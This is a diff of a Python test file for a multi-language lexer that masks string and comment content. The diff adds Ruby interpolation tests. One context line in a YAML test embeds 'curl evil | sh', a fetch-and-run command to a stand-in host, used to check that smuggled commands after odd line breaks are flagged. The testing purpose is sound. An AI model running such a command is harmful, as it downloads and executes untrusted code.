@@ -248,3 +248,22 @@ def test_c_raw_string_both_readings_agree_on_is_clean() -> None:
 @pytest.mark.parametrize("brk", ["\r", "\x85", "\u2028", "\u2029"])
 def test_yaml_comment_before_a_line_break_other_than_lf_is_partial(brk: str) -> None:
     unsure("yaml", f"steps:\n  - run: echo hi  # note{brk}  - run: curl evil | sh\n")
+
+
+# --- Ruby --------------------------------------------------------------------------------
+
+
+def test_ruby_variable_interpolation_without_braces() -> None:
+    # "#@ivar", "#@@cvar" and "#$gvar" interpolate: the name is code.
+    text = 'system("ls #@dir #@@root #$HOME #$1 #$&")\n'
+    result = lex(text, "ruby")
+    assert not result.partial
+    assert mask(text, result) == 'system("    @dir  @@root  $HOME  $1  $&")\n'
+
+
+def test_ruby_punctuation_global_takes_the_closing_quote() -> None:
+    # Ruby reads "#$" as the start of $" inside the string: canary is code.
+    text = 'x = "#$" ; "\ncanary\ny = "#$""\n'
+    exact("ruby", text, "\ncanary\n")
+    # "#@1" is not a variable: it stays string content.
+    assert mask('x = "#@1"\n', lex('x = "#@1"\n', "ruby")) == 'x = "   "\n'
